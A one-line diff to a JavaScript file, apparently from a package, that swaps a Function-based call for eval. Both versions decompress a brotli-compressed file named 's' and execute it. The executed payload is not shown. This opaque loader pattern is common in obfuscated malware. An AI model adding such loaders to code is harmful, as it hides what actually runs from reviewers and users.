@@ -1,1 +1,1 @@
-Function('require',require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s')))(require)
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/s'))+'')
